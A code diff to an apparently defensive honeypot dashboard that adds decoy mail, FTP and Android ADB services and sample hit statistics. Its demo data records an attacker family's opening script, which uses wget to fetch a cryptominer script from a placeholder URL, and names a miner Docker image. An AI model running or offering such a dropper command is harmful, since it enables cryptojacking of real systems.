@@ -1200,7 +1200,12 @@ const DECOY=[
   ['pulsar','Pulsar admin','8080',['  ))  )) ',' |( || )|',' |     | '],'uploads','requests'],
   ['btc','Bitcoin Core','8332',[' .-----. ',' ( BTC ) ','  `---`  '],'heists','calls'],
   ['galah','Galah LLM honeypot','8888',[' /\\_/\\ ','|* LLM|',' \\___/ '],'exploit probes','requests'],
-  ['gopot','go-pot tarpit','8089',['.=====.','|$key$|','|$key$|'],'long holds','requests']];
+  ['gopot','go-pot tarpit','8089',['.=====.','|$key$|','|$key$|'],'long holds','requests'],
+  ['smtp','Postfix :25','25',['  ___  ',' |@ | ',' |__|>'],'logins & spam','connects'],
+  ['pop3','POP3 :110','110',[' .--. ',' |> | ',' `--\' '],'logins','connects'],
+  ['imap','Dovecot :143','143',[' [=]  ',' |#|=>',' [_]  '],'logins','connects'],
+  ['ftp','ProFTPD :21','21',[' _-FTP ','|_ _ >','|____|'],'files moved','connects'],
+  ['adb','Android ADB :5555','5555',[' .---. ',' |[o]| ',' |___|>'],'commands','connects']];
 const AITRAP=[
   ['ollama','Free GPU (Ollama)','11434',[' [GPU] ','|~~~~~|',' 0.5w/s'],'stolen prompts','requests'],
   ['gateway','Bait AI key','8088',[' sk-proj ','[*****]=>',' /v1/ x '],'key uses','requests'],
@@ -1669,7 +1674,7 @@ const demo=()=>{
   if(location.hash==='#public'){PUBLIC=true;for(const id of ['unlockRow','demoBox','bossBox'])$(id).hidden=true;$('credit').hidden=false;$('stat').textContent='Demo of the public page'}
   const ag=m=>new Date(now-m*60000).toISOString();
   DEC={mazePages:48210,ssh:{hits:1320,big:141,last:ag(2)},telnet:{hits:2210,big:388,last:ag(1)},mcp:{hits:9,big:9,last:ag(300)},maze:{hits:4821,big:0,last:ag(4)},
-    wp:{hits:960,big:860,last:ag(3)},ollama:{hits:410,big:37,last:ag(6)},vector:{hits:26,big:5,last:ag(200)},agentbait:{hits:61,big:23,last:ag(40)},gateway:{hits:19,big:7,last:ag(95)},canary:{hits:12,big:12,last:ag(1)},burner:{hits:388,big:388,extra:137,last:ag(1)},aiop:{hits:3,big:3,last:ag(16)},docker:{hits:1840,big:63,last:ag(3)},bait:{hits:44,big:44,last:ag(25)},es:{hits:310,big:12,last:ag(90)},eth:{hits:120,big:3,last:ag(700)},redis:{hits:540,big:61,last:ag(8)},weblogic:{hits:640,big:9,last:ag(35)},pulsar:{hits:88,big:2,last:ag(150)},btc:{hits:1302,big:14,last:ag(11)},galah:{hits:230,big:6,last:ag(42)},gopot:{hits:57,big:9,last:ag(70)}};
+    wp:{hits:960,big:860,last:ag(3)},ollama:{hits:410,big:37,last:ag(6)},vector:{hits:26,big:5,last:ag(200)},agentbait:{hits:61,big:23,last:ag(40)},gateway:{hits:19,big:7,last:ag(95)},canary:{hits:12,big:12,last:ag(1)},burner:{hits:388,big:388,extra:137,last:ag(1)},aiop:{hits:3,big:3,last:ag(16)},docker:{hits:1840,big:63,last:ag(3)},bait:{hits:44,big:44,last:ag(25)},es:{hits:310,big:12,last:ag(90)},eth:{hits:120,big:3,last:ag(700)},redis:{hits:540,big:61,last:ag(8)},weblogic:{hits:640,big:9,last:ag(35)},pulsar:{hits:88,big:2,last:ag(150)},btc:{hits:1302,big:14,last:ag(11)},galah:{hits:230,big:6,last:ag(42)},gopot:{hits:57,big:9,last:ag(70)},smtp:{hits:2841,big:163,last:ag(4)},pop3:{hits:912,big:118,last:ag(9)},imap:{hits:1404,big:201,last:ag(7)},ftp:{hits:376,big:41,last:ag(23)},adb:{hits:519,big:88,last:ag(13)}};
   const M=(ip,name,species,rarity,cc,country)=>({ip,name,species,rarity,cc,country});
   FAM=[{id:'a1',name:'Rusty Hydra',size:14,countries:6,first:ag(60*24*9),last:ag(3),
       traits:[{kind:'host',label:'same dropper host',value:'[link]',n:11},{kind:'script',label:'same opening script',value:'cd /tmp ⏎ wget http://URL/xmrig.sh ⏎ chmod 0 xmrig.sh',n:9},{kind:'image',label:'same Docker image',value:'kinsing/miner:latest',n:4}],
